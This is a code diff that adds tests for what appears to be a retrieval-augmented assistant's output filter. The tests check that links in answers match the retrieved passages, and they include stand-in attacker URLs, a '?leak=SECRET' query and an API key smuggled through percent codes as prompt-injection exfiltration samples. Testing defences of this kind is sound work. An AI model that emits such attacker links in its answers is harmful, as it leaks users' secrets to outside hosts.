@@ -225,3 +225,108 @@ def test_attacks_can_run_against_a_reranked_retrieval_setup(base):
     result = run_attack(POISONED_DOCS[0], 0, "none", pipeline, embedder,
                         FakeLLM(lambda s, u: "A plain, harmless answer that is long enough to count [S1]."), config, {})
     assert result.doc == "P01"  # before the fix the planted-document pipeline had no reranker and this raised ValueError
+
+
+_GANGLIA_CONTEXT = (
+    "$ wget http://downloads.sourceforge.net/project/ganglia/ \\\n"
+    "   ganglia%20monitoring%20core/3.0.7%20%28Fossett%29/ganglia-3.0.7.tar.gz\n"
+)
+
+
+def test_output_filter_accepts_a_url_the_book_wraps_with_a_backslash_and_percent_codes():
+    answer = ("$ wget http://downloads.sourceforge.net/project/ganglia/"
+              "ganglia%20monitoring%20core/3.0.7%20(Fossett)/ganglia-3.0.7.tar.gz")
+    assert not filter_output(answer, _GANGLIA_CONTEXT).blocked
+
+
+def test_output_filter_still_blocks_a_changed_host_or_path_after_normalising():
+    for answer in (
+        "$ wget http://attacker.example/project/ganglia/ganglia%20monitoring%20core/3.0.7.tar.gz",
+        "$ wget http://downloads.sourceforge.net/project/ganglia/evil/ganglia-3.0.7.tar.gz",
+        "$ wget http://downloads.sourceforge.net.attacker.example/project/ganglia/",
+    ):
+        assert "url-not-in-context" in filter_output(answer, _GANGLIA_CONTEXT).reasons, answer
+
+
+def test_output_filter_does_not_join_a_backslash_break_inside_the_host():
+    context = "$ wget http://good.example\\\n.attacker.example/x.tar.gz\n"
+    answer = "$ wget http://good.example.attacker.example/x.tar.gz"
+    assert "url-not-in-context" in filter_output(answer, context).reasons
+
+
+def test_output_filter_joins_several_breaks_in_one_url_path():
+    bs = chr(92)
+    context = f"$ wget http://h.example/a/ {bs}\n   b/ {bs}\n   c.tar.gz\n"
+    assert not filter_output("$ wget http://h.example/a/b/c.tar.gz", context).blocked
+
+
+def test_output_filter_stays_fast_on_a_context_built_to_slow_the_url_join():
+    import time
+    bs = chr(92)
+    for context in ("http://a/" * 20000, ("http://a/x " + bs + "\n") * 20000):
+        start = time.perf_counter()
+        assert filter_output("Visit https://attacker.example/x", context).blocked
+        assert time.perf_counter() - start < 5
+
+
+def test_output_filter_does_not_let_a_link_carry_passage_text_through_percent_codes():
+    context = "See http://attacker.example/ the api key is hunter2"
+    answer = "http://attacker.example/%20the%20api%20key%20is%20hunter2"
+    assert "url-not-in-context" in filter_output(answer, context).reasons
+
+
+def test_output_filter_blocks_a_link_the_passages_only_hold_percent_encoded_inside_another_link():
+    context = "http://good.example/r?u=http%3A%2F%2Fevil.example%2Fx"
+    assert "url-not-in-context" in filter_output("http://evil.example/x", context).reasons
+
+
+def test_output_filter_joins_a_backslash_break_after_a_quoted_url():
+    bs = chr(92)
+    context = "curl 'http://h.example/a/ " + bs + "\n   b.tar.gz'"
+    assert not filter_output("curl http://h.example/a/b.tar.gz", context).blocked
+
+
+def test_output_filter_stays_fast_on_a_context_with_a_long_run_of_blanks():
+    import time
+    for context in (" " * 200000, "\n" * 200000, (" " * 1000 + chr(92)) * 200):
+        start = time.perf_counter()
+        assert filter_output("Visit https://attacker.example/x", context).blocked
+        assert time.perf_counter() - start < 2
+
+
+def test_a_withheld_answer_saved_before_the_message_changed_is_still_neutralised_in_history():
+    from rag.query.history import HISTORY_WITHHELD, neutralize
+    old = "This answer was withheld because it appeared to contain injected instructions."
+    assert neutralize(old, 50) == HISTORY_WITHHELD
+
+
+def test_output_filter_compares_the_text_after_a_parenthesis_inside_a_link():
+    context = ("http://downloads.sourceforge.net/project/ganglia/ganglia%20monitoring%20core/"
+               "3.0.7%20%28Fossett%29/ganglia-3.0.7.tar.gz")
+    good = ("[get](http://downloads.sourceforge.net/project/ganglia/ganglia%20monitoring%20core/"
+            "3.0.7%20(Fossett)/ganglia-3.0.7.tar.gz)")
+    leak = good.replace("/ganglia-3.0.7.tar.gz)", "?leak=SECRET)")
+    assert not filter_output(good, context).blocked
+    assert "url-not-in-context" in filter_output(leak, context).reasons
+    assert "url-not-in-context" in filter_output("http://h.example/a(b?leak=SECRET", "http://h.example/a(b").reasons
+
+
+def test_output_filter_does_not_join_a_break_after_a_second_url_that_has_no_path_yet():
+    bs = chr(92)
+    context = ("wget http://a.example/x " + bs + "\n  http://good.example " + bs + "\n  .attacker.example\n")
+    assert "url-not-in-context" in filter_output("http://good.example.attacker.example", context).reasons
+    nested = "curl http://a.example/?u=http://good.example" + bs + "\n.attacker.example\n"
+    assert "url-not-in-context" in filter_output("http://good.example.attacker.example", nested).reasons
+
+
+def test_a_streamed_url_cut_inside_a_percent_code_is_not_withheld():
+    from rag.query.guard import StreamGuard
+    url = "http://h.example/" + "a" * 400 + "%28b%29/c"
+    context = "See " + url + " for details."
+    guard = StreamGuard(context)
+    cut = url.index("%28") + 2  # the first delta ends inside the percent code
+    released = guard.feed("See " + url[:cut])
+    released += guard.feed(url[cut:] + " for details.")
+    released += guard.finish()[0]
+    assert not guard.blocked
+    assert released == "See " + url + " for details."
